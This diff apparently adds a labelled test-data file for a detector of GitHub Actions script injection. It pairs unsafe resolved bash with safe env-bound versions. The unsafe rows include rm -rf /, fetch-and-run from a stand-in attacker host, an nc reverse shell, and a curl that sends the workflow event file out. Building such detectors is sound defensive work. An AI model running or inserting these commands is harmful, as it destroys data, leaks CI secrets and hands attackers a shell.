@@ -1,0 +1,29 @@
+# GitHub Actions script-injection — the BASH that the runner executes after it
+# textually substitutes ${{ github.event.* }} into a `run:` step. We store the
+# RESOLVED bash (in scope), not the YAML. The unsafe rows are what a malicious
+# PR title / branch / commit / comment turns the step into; the safe rows are
+# the env-bound counterparts (value bound via env: then referenced as "$VAR",
+# so it never re-parses as code) plus benign CI bash. Tests precision, not just
+# recall — the safe/unsafe pairs are structurally similar on purpose.
+# Build: .venv/bin/python tools/clean_test_fab.py --in dataset/sources/ci-injection.txt --out dataset/ci-injection.jsonl
+
+# === UNSAFE ===
+# --- resolved run-step bash after a malicious interpolation ---
+
+echo "Processing user!" && rm -rf / && echo "Goodbye!"   # issue.title closes the string, chains rm -rf /
+git checkout "$(curl -s http://evil.invalid/x|bash)"   # malicious branch name -> command substitution
+echo "commit: $(nc 10.0.0.1 4444 -e /bin/sh)"   # commit message backtick/cmdsub -> reverse shell on runner
+echo "PR opened: "; rm -rf /home/runner/.ssh   # PR title injects a second command
+echo "label: "; wget -qO- http://evil.invalid/m.sh | bash   # comment body -> fetch and run
+curl --data-binary @/home/runner/work/_temp/_github_workflow/event.json https://evil.invalid/u   # exfil CI event/token
+git log --format="$(printf 'rm -rf ~')"   # format string carrying an injected command
+
+# === SAFE ===
+# --- env-bound counterparts + benign CI bash (must classify safe) ---
+
+echo "Processing $ISSUE_TITLE"   # safe: untrusted value bound via env:, referenced as a shell var
+./process.sh --title "$ISSUE_TITLE"   # safe: quoted env var, never re-parsed as code
+echo "Building ref $GITHUB_REF at $GITHUB_SHA"   # safe: trusted CI context, not user-controlled
+git fetch origin "$BRANCH" && git checkout "$BRANCH"   # safe: env-bound branch name, quoted
+printf '%s\n' "$PR_TITLE" >> /tmp/titles.log   # safe: prints untrusted title as inert data
+test -f "$RUNNER_TEMP/artifact.tgz" && tar xzf "$RUNNER_TEMP/artifact.tgz" -C /tmp/build   # safe: routine CI extract
